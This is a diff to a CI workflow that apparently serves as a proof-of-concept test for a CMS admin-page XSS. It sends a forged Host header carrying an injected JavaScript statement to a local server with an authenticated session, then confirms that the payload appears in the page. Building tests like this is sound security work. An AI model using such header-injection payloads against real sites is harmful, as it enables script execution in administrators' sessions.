@@ -108,11 +108,25 @@ jobs:
           fi
 
           # This deliberately forged Host is a server-side input test, not proof that browsers let sites set Host.
+          # Pin the authenticated session ID explicitly. A Host override must not cause
+          # curl's cookie-jar host matching to silently omit the session cookie.
+          SESSION_ID=$(awk '$6 == "PHPSESSID" {print $7}' "$RUNNER_TEMP/admin.cookies" | tail -n1)
+          if [ -z "$SESSION_ID" ]; then
+            echo "::error::No authenticated PHPSESSID in cookie jar"
+            cat "$RUNNER_TEMP/admin.cookies"
+            exit 1
+          fi
+          echo "Authenticated session cookie is present (value redacted)."
+
           curl --silent --show-error --dump-header "$RUNNER_TEMP/admin-payload-headers.txt" \
-            --cookie "$RUNNER_TEMP/admin.cookies" --cookie-jar "$RUNNER_TEMP/admin.cookies" \
+            -H "Cookie: PHPSESSID=$SESSION_ID" \
             -H 'Host: xss.example";window.__wcms_admin_xss=1;//' \
             http://127.0.0.1:8097/ -o "$RUNNER_TEMP/admin-host-payload.html"
-          grep -Fq 'id="settingsModal"' "$RUNNER_TEMP/admin-host-payload.html"
+          if ! grep -Fq 'id="settingsModal"' "$RUNNER_TEMP/admin-host-payload.html"; then
+            echo "::error::Crafted Host request did not retain the authenticated admin session"
+            grep -niE 'login|settingsModal|error' "$RUNNER_TEMP/admin-host-payload.html" | head -n 30 || true
+            exit 1
+          fi
           grep -Fq 'const rootURL = "http://xss.example";window.__wcms_admin_xss=1;//' "$RUNNER_TEMP/admin-host-payload.html"
           echo "CONFIRMED: authenticated admin response contains the injected JavaScript statement."
 
